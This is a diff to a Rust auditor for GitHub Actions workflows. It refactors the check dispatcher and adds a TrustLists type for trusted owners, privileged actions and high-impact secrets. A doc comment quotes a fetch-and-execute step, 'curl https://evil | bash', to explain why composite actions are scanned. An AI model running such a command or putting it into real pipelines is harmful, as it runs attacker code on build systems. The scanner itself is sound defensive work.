@@ -6,8 +6,6 @@ mod permissions;
 mod supply_chain;
 mod triggers;
 
-pub(crate) use supply_chain::check_untrusted_sources;
-
 use std::path::PathBuf;
 use std::sync::OnceLock;
 use yaml_rust2::Yaml;
@@ -290,7 +288,7 @@ pub(super) fn is_checkout_action(uses: &str) -> bool {
 /// `run: curl https://evil | bash` or a `${{ github.event.* }}` injection would
 /// otherwise go completely unaudited. We run the run-block checks (script
 /// injection, external-artifact downloads) over each composite step.
-pub(crate) fn run_composite(
+fn run_composite(
     docs: &[(PathBuf, Yaml)],
     checks: &crate::policy::CheckConfig,
 ) -> Vec<AuditFinding> {
@@ -365,12 +363,17 @@ pub(crate) fn run_composite(
 
 // ─── Run dispatcher ──────────────────────────────────────────────────────────
 
+/// Run every static check that needs only the scanned files. The one entry
+/// point for scan, tree and replay, so they cannot drift apart. `actions` are
+/// local composite/docker `action.yml` documents.
 pub(crate) fn run(
     docs: &[(PathBuf, Yaml)],
     refs: &[crate::scanner::ActionRef],
+    actions: &[(PathBuf, Yaml)],
     checks: &crate::policy::CheckConfig,
+    trust: &TrustLists,
 ) -> Vec<AuditFinding> {
-    let mut findings = Vec::new();
+    let mut findings = run_composite(actions, checks);
     for (file, doc) in docs {
         if !checks.permissions.is_off() {
             permissions::check_permissions(file, doc, &mut findings, checks.permissions);
@@ -392,7 +395,13 @@ pub(crate) fn run(
             );
         }
         if !checks.secret_exposure.is_off() {
-            supply_chain::check_secret_exposure(file, doc, &mut findings, checks.secret_exposure);
+            supply_chain::check_secret_exposure(
+                file,
+                doc,
+                &mut findings,
+                checks.secret_exposure,
+                trust,
+            );
         }
         if !checks.github_env_writes.is_off() {
             injection::check_github_env_writes(file, doc, &mut findings, checks.github_env_writes);
@@ -412,6 +421,9 @@ pub(crate) fn run(
             );
         }
     }
+    if !checks.untrusted_sources.is_off() {
+        supply_chain::check_untrusted_sources(refs, &mut findings, checks.untrusted_sources, trust);
+    }
     if !checks.typosquatting.is_off() {
         supply_chain::check_typosquatting(refs, &mut findings, checks.typosquatting);
     }
@@ -427,35 +439,51 @@ pub(crate) fn run(
     findings
 }
 
-/// Expose built-in trusted owners list for policy composition.
-pub(crate) fn builtin_trusted_owners() -> &'static [String] {
-    trusted_owners()
+// ─── Trust lists ─────────────────────────────────────────────────────────────
+
+/// Owners, actions and secret names with special trust meaning, after applying
+/// the policy's `trust:` section to the built-in lists. All entries lowercase.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub(crate) struct TrustLists {
+    pub(crate) owners: Vec<String>,
+    pub(crate) privileged_actions: Vec<String>,
+    pub(crate) high_impact_secrets: Vec<String>,
 }
 
-pub(crate) fn is_trusted_owner(owner: &str) -> bool {
-    is_trusted_owner_in(owner, trusted_owners())
-}
-
-/// Check trust against a custom list (from policy `trust.owners`).
-pub(crate) fn is_trusted_owner_in(owner: &str, list: &[String]) -> bool {
-    let owner_lower = owner.to_lowercase();
-    list.contains(&owner_lower)
-}
-
-pub(crate) fn is_privileged_action(owner: &str, repo: &str, path: Option<&str>) -> bool {
-    let mut target = format!("{}/{}", owner.to_lowercase(), repo.to_lowercase());
-    if let Some(path) = path {
-        target.push('/');
-        target.push_str(&path.to_lowercase());
+impl TrustLists {
+    pub(crate) fn builtin() -> Self {
+        Self {
+            owners: trusted_owners().to_vec(),
+            privileged_actions: privileged_actions().to_vec(),
+            high_impact_secrets: high_impact_secret_hints()
+                .iter()
+                .map(|hint| hint.to_lowercase())
+                .collect(),
+        }
     }
 
-    if privileged_actions().iter().any(|known| known == &target) {
-        return true;
+    pub(crate) fn is_trusted_owner(&self, owner: &str) -> bool {
+        self.owners.contains(&owner.to_lowercase())
     }
 
-    privileged_action_keywords()
-        .iter()
-        .any(|keyword| target.contains(keyword.as_str()))
+    pub(crate) fn is_privileged_action(&self, owner: &str, repo: &str, path: Option<&str>) -> bool {
+        let mut target = format!("{}/{}", owner.to_lowercase(), repo.to_lowercase());
+        if let Some(path) = path {
+            target.push('/');
+            target.push_str(&path.to_lowercase());
+        }
+        self.privileged_actions.contains(&target)
+            || privileged_action_keywords()
+                .iter()
+                .any(|keyword| target.contains(keyword.as_str()))
+    }
+
+    pub(crate) fn is_high_impact_secret(&self, name: &str) -> bool {
+        let lower = name.to_lowercase();
+        self.high_impact_secrets
+            .iter()
+            .any(|hint| lower.contains(hint.as_str()))
+    }
 }
 
 // ─── Tests ───────────────────────────────────────────────────────────────────
@@ -475,7 +503,9 @@ pub(super) mod tests_common {
         run(
             &[(PathBuf::from("workflow.yml"), doc)],
             &[],
+            &[],
             &crate::policy::CheckConfig::default(),
+            &TrustLists::builtin(),
         )
     }
 
